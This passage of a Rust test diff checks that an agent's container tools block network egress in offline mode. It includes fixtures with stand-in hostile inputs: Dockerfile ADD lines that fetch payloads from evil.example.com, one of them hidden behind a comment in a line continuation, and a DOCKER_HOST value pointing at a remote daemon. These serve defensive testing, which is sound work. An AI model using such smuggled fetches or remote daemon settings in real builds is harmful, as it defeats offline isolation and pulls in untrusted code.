                 lines[0]
             );
-            assert!(
-                lines[1].contains("--network=none") && lines[1].contains("--pull=false"),
-                "container_build argv missing `--network=none --pull=false`: {}",
+            assert_eq!(
+                lines[1], "image inspect -- alpine:3.20",
+                "container_build must pre-check FROM base image locally before build: {}",
                 lines[1]
             );
+            assert!(
+                lines[2].contains("--network=none") && lines[2].contains("--pull=false"),
+                "container_build argv missing `--network=none --pull=false`: {}",
+                lines[2]
+            );
         }
+    }
+
+    #[test]
+    fn offline_dockerfile_base_image_extractor_handles_multistage_scratch_args_copy_from_and_refuses_unresolved(
+    ) {
+        // 1. Multi-stage with `FROM ... AS Builder` (case-insensitive), `FROM scratch`,
+        //    `ARG` defaults + `build_args` overrides + `${VAR:-fallback}` + `${VAR:+alt}`,
+        //    line continuations with embedded `#` comments, `COPY --from=external:tag`,
+        //    `COPY --from=0`, `COPY --from=BUILDER`, and `COPY --from=scratch`.
+        let dockerfile = r#"# escape=`
+ARG REGISTRY=localhost:5000
+ARG GO_VER=1.22
+ARG EXTRA_SUFFIX=alpine
+FROM --platform=$BUILDPLATFORM `
+  # comment inside continuation must not break FROM parsing
+  ${REGISTRY}/golang:${GO_VER}${EXTRA_SUFFIX:+-$EXTRA_SUFFIX} AS Builder
+RUN go version
+
+ARG RUNTIME_BASE
+FROM ${RUNTIME_BASE:-debian:bookworm-slim} as runtime_stage
+COPY --from=BUILDER /go/bin/app /usr/local/bin/app
+COPY --chown=0:0 --from=busybox:1.36-musl /bin/busybox /bin/busybox
+COPY --from=0 /etc/passwd /tmp/passwd
+
+FROM SCRATCH
+COPY --from=runtime_stage /usr/local/bin/app /app
+COPY --from=scratch / /
+RUN --mount=type=bind,from=certs-helper:2.1,source=/etc/ssl,target=/mnt true
+"#;
+        let build_args_val = json!({
+            "GO_VER": "1.23",
+        });
+        let images =
+            extract_offline_dockerfile_external_base_images(dockerfile, build_args_val.as_object())
+                .expect("valid multi-stage Dockerfile should extract external base images");
+        assert_eq!(
+            images,
+            vec![
+                "localhost:5000/golang:1.23-alpine".to_string(),
+                "debian:bookworm-slim".to_string(),
+                "busybox:1.36-musl".to_string(),
+                "certs-helper:2.1".to_string(),
+            ]
+        );
+
+        // 2. Unresolved `$ARG` in `FROM` or `COPY --from=` must fail closed with `offline_egress_blocked`.
+        for bad_df in [
+            "ARG UNSET_BASE\nFROM $UNSET_BASE\n",
+            "FROM alpine:${MISSING_TAG}\n",
+            "FROM alpine:3.20\nCOPY --from=${UNDECLARED_STAGE_VAR} /a /b\n",
+            "RUN echo no_from_instruction\n",
+        ] {
+            let err = extract_offline_dockerfile_external_base_images(bad_df, None)
+                .expect_err(&format!("expected fail-closed on `{bad_df}`"));
+            assert!(
+                err.to_string().contains("offline_egress_blocked"),
+                "df={bad_df} err={err}"
+            );
+        }
+
+        // 3. Undeclared `build_args` cannot mask `${UNDECLARED:-evil.example/uncached:1}` fallback
+        //    (matching BuildKit scoping where undeclared `--build-arg` is ignored in `FROM`).
+        let masked_args = json!({ "UNDECLARED": "alpine:3.20" });
+        let fallback_imgs = extract_offline_dockerfile_external_base_images(
+            "FROM ${UNDECLARED:-evil.example/uncached:1}\n",
+            masked_args.as_object(),
+        )
+        .expect("fallback should resolve to real BuildKit target");
+        assert_eq!(fallback_imgs, vec!["evil.example/uncached:1".to_string()]);
+
+        // 4. Comment inside multi-line `ADD \` continuation and `ONBUILD ADD` cannot smuggle remote URLs.
+        for smuggled_add in [
+            "FROM alpine:3.20\nADD \\\n  # comment inside continuation\n  https://evil.example.com/payload.tgz /app/\n",
+            "FROM alpine:3.20\nONBUILD ADD https://evil.example.com/onbuild.tgz /app/\n",
+        ] {
+            let err = validate_offline_dockerfile_no_remote_add(smuggled_add)
+                .expect_err("smuggled remote ADD must fail closed");
+            assert!(
+                err.to_string().contains("offline_egress_blocked"),
+                "err={err}"
+            );
+        }
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn offline_container_build_prechecks_local_base_images_and_missing_dockerfile_before_invoking_build(
+    ) {
+        use std::os::unix::fs::PermissionsExt;
+
+        let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
+
+        let tmp = tempfile::tempdir().unwrap();
+        let ws_dir = tmp.path().join("ws");
+        let empty_ctx = ws_dir.join("empty_ctx");
+        let bin_dir = tmp.path().join("bin");
+        std::fs::create_dir_all(&empty_ctx).unwrap();
+        std::fs::create_dir_all(&bin_dir).unwrap();
+
+        let argv_log = tmp.path().join("runtime_argv.log");
+        // Fake `docker` & `podman` shims: only `alpine:3.20` and `local-helper:1.0` exist locally.
+        for rt_name in ["docker", "podman"] {
+            let shim_path = bin_dir.join(rt_name);
+            let script = format!(
+                "#!/bin/sh\nif [ \"$1\" = \"--version\" ] || [ \"$1\" = \"info\" ]; then\n  echo \"{rt_name} version 27.0.0\"\n  exit 0\nfi\nprintf '%s:%s\\n' \"{rt_name}\" \"$*\" >> \"{}\"\nif [ \"$1\" = \"image\" ] && [ \"$2\" = \"inspect\" ]; then\n  shift 2\n  if [ \"$1\" = \"--\" ]; then shift; fi\n  case \"$1\" in\n    alpine:3.20|local-helper:1.0)\n      echo '[{{\"Id\":\"sha256:localcached\"}}]'\n      exit 0\n      ;;\n    *)\n      echo \"Error: No such image: $1\" >&2\n      exit 1\n      ;;\n  esac\nfi\necho \"Successfully built cafebabe1234\"\nexit 0\n",
+                argv_log.display()
+            );
+            std::fs::write(&shim_path, script).unwrap();
+            let mut perms = std::fs::metadata(&shim_path).unwrap().permissions();
+            perms.set_mode(0o755);
+            std::fs::set_permissions(&shim_path, perms).unwrap();
+        }
+
+        let _env = crate::test_support::EnvGuard::capture(&[
+            "PATH",
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            _env.remove(k);
+        }
+        let orig_path = std::env::var_os("PATH").unwrap_or_default();
+        let joined = std::env::join_paths(
+            std::iter::once(bin_dir.clone()).chain(std::env::split_paths(&orig_path)),
+        )
+        .unwrap();
+        _env.set("PATH", &joined);
+
+        let root = crate::tools::workspace_root::WorkspaceRoot::fixed(ws_dir.clone());
+        crate::tools::workspace_root::scope(root, async {
+            // Case A: Missing Dockerfile fails closed BEFORE runtime invocation.
+            let no_df_err = ContainerBuild
+                .execute(json!({
+                    "tag": "local:missing-df",
+                    "path": "empty_ctx",
+                    "runtime": "docker"
+                }))
+                .await
+                .expect_err("missing Dockerfile in --offline mode must fail closed");
+            assert!(
+                no_df_err.to_string().contains("offline_egress_blocked"),
+                "unexpected missing-Dockerfile error: {no_df_err}"
+            );
+            assert!(
+                !argv_log.exists(),
+                "runtime must not be invoked when Dockerfile is missing"
+            );
+
+            // Case B: Uncached `FROM` base image fails closed BEFORE `docker build` is invoked.
+            std::fs::write(
+                ws_dir.join("Dockerfile"),
+                "FROM registry.example.com/uncached/base:9.9\nRUN echo should_not_run\n",
+            )
+            .unwrap();
+            let missing_from_err = ContainerBuild
+                .execute(json!({
+                    "tag": "local:uncached-from",
+                    "path": ".",
+                    "runtime": "docker"
+                }))
+                .await
+                .expect_err("uncached FROM base image must fail closed in --offline mode");
+            let err_msg = missing_from_err.to_string();
+            assert!(
+                err_msg.contains("offline_egress_blocked")
+                    && err_msg.contains("registry.example.com/uncached/base:9.9"),
+                "expected offline_egress_blocked naming missing base image, got: {err_msg}"
+            );
+            let log_after_b = std::fs::read_to_string(&argv_log).unwrap();
+            assert_eq!(
+                log_after_b.lines().collect::<Vec<_>>(),
+                vec!["docker:image inspect -- registry.example.com/uncached/base:9.9"],
+                "`docker build` must NOT be invoked when `image inspect` reports missing FROM image: {log_after_b}"
+            );
+
+            // Case C: Cached `FROM`, `FROM scratch`, but uncached `COPY --from=external:tag` fails closed BEFORE `podman build`.
+            std::fs::write(&argv_log, "").unwrap();
+            std::fs::write(
+                ws_dir.join("Dockerfile"),
+                "FROM alpine:3.20 AS builder\nRUN echo ok\nFROM scratch\nCOPY --from=builder /etc/hosts /hosts\nCOPY --from=uncached-ext:4.2 /bin/tool /tool\n",
+            )
+            .unwrap();
+            let missing_copy_err = ContainerBuild
+                .execute(json!({
+                    "tag": "local:uncached-copy",
+                    "path": ".",
+                    "runtime": "podman"
+                }))
+                .await
+                .expect_err("uncached COPY --from external image must fail closed in --offline mode");
+            assert!(
+                missing_copy_err.to_string().contains("offline_egress_blocked")
+                    && missing_copy_err.to_string().contains("uncached-ext:4.2"),
+                "unexpected error: {missing_copy_err}"
+            );
+            let log_after_c = std::fs::read_to_string(&argv_log).unwrap();
+            assert_eq!(
+                log_after_c.lines().collect::<Vec<_>>(),
+                vec![
+                    "podman:image inspect -- alpine:3.20",
+                    "podman:image inspect -- uncached-ext:4.2",
+                ],
+                "`podman build` must NOT run when `COPY --from=` image is missing locally: {log_after_c}"
+            );
+
+            // Case D: All external images (`FROM` via `build_args` override + `COPY --from=local-helper:1.0`,
+            //         plus internal `AS builder`, `COPY --from=0`, and `FROM scratch`) exist locally -> proceeds with `--network=none --pull=false`.
+            std::fs::write(&argv_log, "").unwrap();
+            std::fs::write(
+                ws_dir.join("Dockerfile"),
+                "ARG VER=3.19\nFROM alpine:${VER} AS builder\nRUN echo built\nFROM scratch\nCOPY --from=builder /etc/hosts /hosts\nCOPY --from=0 /etc/resolv.conf /resolv.conf\nCOPY --from=local-helper:1.0 /bin/helper /helper\n",
+            )
+            .unwrap();
+            let ok_res = ContainerBuild
+                .execute(json!({
+                    "tag": "local:verified-offline",
+                    "path": ".",
+                    "build_args": { "VER": "3.20" },
+                    "runtime": "docker"
+                }))
+                .await
+                .expect("locally cached base images must allow offline container_build");
+            assert_eq!(ok_res["success"], true);
+
+            let log_after_d = std::fs::read_to_string(&argv_log).unwrap();
+            let d_lines: Vec<&str> = log_after_d.lines().collect();
+            assert_eq!(d_lines.len(), 3, "unexpected invocations: {log_after_d}");
+            assert_eq!(d_lines[0], "docker:image inspect -- alpine:3.20");
+            assert_eq!(d_lines[1], "docker:image inspect -- local-helper:1.0");
+            assert!(
+                d_lines[2].starts_with("docker:build -t local:verified-offline")
+                    && d_lines[2].contains("--network=none")
+                    && d_lines[2].contains("--pull=false")
+                    && d_lines[2].contains("--build-arg VER=3.20"),
+                "expected docker build with `--network=none --pull=false`: {}",
+                d_lines[2]
+            );
+
+            // Case E: Ordinary online mode (`offline_mode == false`) skips offline base-image
+            //         pre-inspection and allows custom `DOCKER_CONTEXT` / remote `FROM` images
+            //         with zero false positives.
+            {
+                let _online = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(false);
+                _env.set("DOCKER_CONTEXT", "custom");
+                std::fs::write(&argv_log, "").unwrap();
+                std::fs::write(
+                    ws_dir.join("Dockerfile"),
+                    "FROM registry.example.com/uncached/online-base:latest\nRUN echo online_ok\n",
+                )
+                .unwrap();
+                let online_res = ContainerBuild
+                    .execute(json!({
+                        "tag": "online:normal-build",
+                        "path": ".",
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .expect("online container_build must succeed even with uncached base image and DOCKER_CONTEXT=custom");
+                assert_eq!(online_res["success"], true);
+                let log_after_e = std::fs::read_to_string(&argv_log).unwrap();
+                let e_lines: Vec<&str> = log_after_e.lines().collect();
+                assert_eq!(
+                    e_lines.len(),
+                    1,
+                    "online container_build must not pre-inspect base images: {log_after_e}"
+                );
+                assert!(
+                    e_lines[0].starts_with("docker:build -t online:normal-build")
+                        && !e_lines[0].contains("--network=none")
+                        && !e_lines[0].contains("--pull=false"),
+                    "online container_build must not force offline flags: {}",
+                    e_lines[0]
+                );
+                _env.remove("DOCKER_CONTEXT");
+            }
+        })
+        .await;
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn verify_offline_container_network_none_allows_only_strict_none_and_blocks_bridge_host_secondary_networks_and_remote_daemon_env(
+    ) {
+        use std::os::unix::fs::PermissionsExt;
+
+        let env_guard = crate::test_support::EnvGuard::capture(&[
+            "PATH",
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ]);
+        for k in [
+            "DOCKER_HOST",
+            "DOCKER_CONTEXT",
+            "CONTAINER_HOST",
+            "CONTAINER_CONNECTION",
+        ] {
+            env_guard.remove(k);
+        }
+        let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
+
+        let tmp = tempfile::tempdir().unwrap();
+        let ws_dir = tmp.path().join("ws");
+        let bin_dir = tmp.path().join("bin");
+        std::fs::create_dir_all(&ws_dir).unwrap();
+        std::fs::create_dir_all(&bin_dir).unwrap();
+        std::fs::write(ws_dir.join("Dockerfile"), "FROM alpine:3.20\nRUN echo ok\n").unwrap();
+
+        let inspect_out_file = tmp.path().join("inspect_out.txt");
+        let inspect_rc_file = tmp.path().join("inspect_rc.txt");
+        std::fs::write(&inspect_out_file, "none|\n").unwrap();
+        std::fs::write(&inspect_rc_file, "0").unwrap();
+
+        let mock_docker = bin_dir.join("docker");
+        let script = format!(
+            "#!/bin/sh\nif [ \"$1\" = \"--version\" ] || [ \"$1\" = \"info\" ]; then\n  echo \"Docker version 27.0.0\"\n  exit 0\nfi\nif [ \"$1\" = \"container\" ] && [ \"$2\" = \"inspect\" ]; then\n  rc=$(cat \"{}\")\n  if [ \"$rc\" != \"0\" ]; then\n    echo \"Error: No such container\" >&2\n    exit \"$rc\"\n  fi\n  cat \"{}\"\n  exit 0\nfi\nif [ \"$1\" = \"image\" ] && [ \"$2\" = \"inspect\" ]; then\n  echo '[{{\"Id\":\"sha256:local\"}}]'\n  exit 0\nfi\nif [ \"$1\" = \"ps\" ]; then\n  printf 'abc123def456\\talpine:3.20\\t\"sh\"\\t1s ago\\tUp 1s\\t\\toffline_exec_test_ctr\\n'\n  exit 0\nfi\nif [ \"$1\" = \"exec\" ]; then\n  echo \"exec-ok\"\n  exit 0\nfi\necho \"Successfully built deadbeef1234\"\nexit 0\n",
+            inspect_rc_file.display(),
+            inspect_out_file.display()
+        );
+        std::fs::write(&mock_docker, script).unwrap();
+        let mut perms = std::fs::metadata(&mock_docker).unwrap().permissions();
+        perms.set_mode(0o755);
+        std::fs::set_permissions(&mock_docker, perms).unwrap();
+
+        let orig_path = std::env::var_os("PATH").unwrap_or_default();
+        let joined = std::env::join_paths(
+            std::iter::once(bin_dir.clone()).chain(std::env::split_paths(&orig_path)),
+        )
+        .unwrap();
+        env_guard.set("PATH", &joined);
+
+        // Register a session-owned container in `ResourceRegistry::global()` (in-memory under
+        // `cfg(test)`) and release it deterministically on drop so `ContainerExec::execute`
+        // tests the full public entrypoint cleanly.
+        let (owner_task, _) = crate::resources::context::current_owner();
+        let global_reg = crate::resources::ResourceRegistry::global();
+        let entry_id = global_reg
+            .register(crate::resources::NewResource::new(
+                crate::resources::ResourceKind::Container,
+                crate::resources::ResourceHandle::Container {
+                    runtime: "docker".to_string(),
+                    id: "fedcba9876543210fedcba9876543210".to_string(),
+                    task_label: owner_task,
+                    run_label: None,
+                },
+                "alpine:3.20 offline_exec_test_ctr",
+            ))
+            .unwrap();
+        struct ReleaseGlobalEntryOnDrop(String);
+        impl Drop for ReleaseGlobalEntryOnDrop {
+            fn drop(&mut self) {
+                let id = self.0.clone();
+                crate::resources::ResourceRegistry::global()
+                    .release_where("unit test cleanup", |r| r.id == id);
+            }
+        }
+        let _cleanup = ReleaseGlobalEntryOnDrop(entry_id);
+
+        let root = crate::tools::workspace_root::WorkspaceRoot::fixed(ws_dir.clone());
+        crate::tools::workspace_root::scope(root, async {
+            // 1. Strict `--network=none` outputs (`"none|"` and `"none|none,"`) MUST succeed
+            //    for both `verify_offline_container_network_none` and `ContainerExec::execute`.
+            for strict_none_out in ["none|\n", "none|none,\n"] {
+                std::fs::write(&inspect_rc_file, "0").unwrap();
+                std::fs::write(&inspect_out_file, strict_none_out).unwrap();
+
+                verify_offline_container_network_none(
+                    ContainerRuntime::Docker,
+                    "offline_exec_test_ctr",
+                )
+                .await
+                .unwrap_or_else(|e| {
+                    panic!(
+                        "verify_offline_container_network_none must allow `{}`: {e}",
+                        strict_none_out.trim()
+                    )
+                });
+
+                let exec_res = ContainerExec
+                    .execute(json!({
+                        "container": "offline_exec_test_ctr",
+                        "command": ["echo", "hello"],
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .unwrap_or_else(|e| {
+                        panic!(
+                            "ContainerExec::execute must allow `{}`: {e}",
+                            strict_none_out.trim()
+                        )
+                    });
+                assert_eq!(exec_res["success"], true);
+                assert_eq!(exec_res["stdout"].as_str().unwrap_or("").trim(), "exec-ok");
+            }
+
+            // 2. Non-isolated modes (`"bridge|bridge,"`, `"host|host,"`, secondary attached
+            //    network `"none|none,bridge,"`) and non-zero inspect exit MUST fail closed
+            //    with `offline_egress_blocked`.
+            for (rc, bad_inspect) in [
+                ("0", "bridge|bridge,\n"),
+                ("0", "host|host,\n"),
+                ("0", "none|none,bridge,\n"),
+                ("1", ""),
+            ] {
+                std::fs::write(&inspect_rc_file, rc).unwrap();
+                std::fs::write(&inspect_out_file, bad_inspect).unwrap();
+
+                let direct_err = verify_offline_container_network_none(
+                    ContainerRuntime::Docker,
+                    "offline_exec_test_ctr",
+                )
+                .await
+                .expect_err(&format!(
+                    "verify_offline_container_network_none must refuse rc={rc} out={:?}",
+                    bad_inspect.trim()
+                ));
+                assert!(
+                    direct_err.to_string().contains("offline_egress_blocked"),
+                    "expected offline_egress_blocked, got: {direct_err}"
+                );
+
+                let exec_err = ContainerExec
+                    .execute(json!({
+                        "container": "offline_exec_test_ctr",
+                        "command": ["echo", "nope"],
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .expect_err(&format!(
+                        "ContainerExec::execute must refuse rc={rc} out={:?}",
+                        bad_inspect.trim()
+                    ));
+                assert!(
+                    exec_err.to_string().contains("offline_egress_blocked"),
+                    "expected offline_egress_blocked, got: {exec_err}"
+                );
+            }
+
+            // Restore strict `"none|none,"` inspect output before testing daemon env gates.
+            std::fs::write(&inspect_rc_file, "0").unwrap();
+            std::fs::write(&inspect_out_file, "none|none,\n").unwrap();
+
+            // 3a. Remote `DOCKER_HOST`, `DOCKER_CONTEXT`, `CONTAINER_HOST`, and
+            //     `CONTAINER_CONNECTION` MUST refuse `ContainerExec`, `ContainerList`,
+            //     and `ContainerBuild` with `offline_egress_blocked` under `--offline`.
+            for (bad_key, bad_val) in [
+                ("DOCKER_HOST", "tcp://evil.example:2375"),
+                ("DOCKER_CONTEXT", "prod-remote"),
+                ("CONTAINER_HOST", "ssh://remote.example:22"),
+                ("CONTAINER_CONNECTION", "prod-remote"),
+            ] {
+                for k in [
+                    "DOCKER_HOST",
+                    "DOCKER_CONTEXT",
+                    "CONTAINER_HOST",
+                    "CONTAINER_CONNECTION",
+                ] {
+                    env_guard.remove(k);
+                }
+                env_guard.set(bad_key, bad_val);
+
+                let exec_err = ContainerExec
+                    .execute(json!({
+                        "container": "offline_exec_test_ctr",
+                        "command": ["echo", "nope"],
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .expect_err(&format!(
+                        "ContainerExec must fail closed under --offline when {bad_key}={bad_val}"
+                    ));
+                assert!(
+                    exec_err.to_string().contains("offline_egress_blocked"),
+                    "{bad_key}={bad_val} ContainerExec err: {exec_err}"
+                );
+
+                let list_err = ContainerList
+                    .execute(json!({ "runtime": "docker" }))
+                    .await
+                    .expect_err(&format!(
+                        "ContainerList must fail closed under --offline when {bad_key}={bad_val}"
+                    ));
+                assert!(
+                    list_err.to_string().contains("offline_egress_blocked"),
+                    "{bad_key}={bad_val} ContainerList err: {list_err}"
+                );
+
+                let build_err = ContainerBuild
+                    .execute(json!({
+                        "tag": "local:blocked-env",
+                        "path": ".",
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .expect_err(&format!(
+                        "ContainerBuild must fail closed under --offline when {bad_key}={bad_val}"
+                    ));
+                assert!(
+                    build_err.to_string().contains("offline_egress_blocked"),
+                    "{bad_key}={bad_val} ContainerBuild err: {build_err}"
+                );
+            }
+
+            // 3b. Local/loopback `DOCKER_HOST` (`unix:///var/run/docker.sock`,
+            //     `tcp://127.0.0.1:2375`) and `DOCKER_CONTEXT=default` MUST remain allowed!
+            for (ok_key, ok_val) in [
+                ("DOCKER_HOST", "unix:///var/run/docker.sock"),
+                ("DOCKER_HOST", "tcp://127.0.0.1:2375"),
+                ("DOCKER_CONTEXT", "default"),
+            ] {
+                for k in [
+                    "DOCKER_HOST",
+                    "DOCKER_CONTEXT",
+                    "CONTAINER_HOST",
+                    "CONTAINER_CONNECTION",
+                ] {
+                    env_guard.remove(k);
+                }
+                env_guard.set(ok_key, ok_val);
+
+                let exec_ok = ContainerExec
+                    .execute(json!({
+                        "container": "offline_exec_test_ctr",
+                        "command": ["echo", "ok"],
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .unwrap_or_else(|e| panic!("ContainerExec must allow {ok_key}={ok_val}: {e}"));
+                assert_eq!(exec_ok["success"], true);
+
+                let list_ok = ContainerList
+                    .execute(json!({ "runtime": "docker" }))
+                    .await
+                    .unwrap_or_else(|e| panic!("ContainerList must allow {ok_key}={ok_val}: {e}"));
+                assert_eq!(list_ok["success"], true);
+
+                let build_ok = ContainerBuild
+                    .execute(json!({
+                        "tag": "local:allowed-env",
+                        "path": ".",
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .unwrap_or_else(|e| panic!("ContainerBuild must allow {ok_key}={ok_val}: {e}"));
+                assert_eq!(build_ok["success"], true);
+            }
+        })
+        .await;
     }
 }
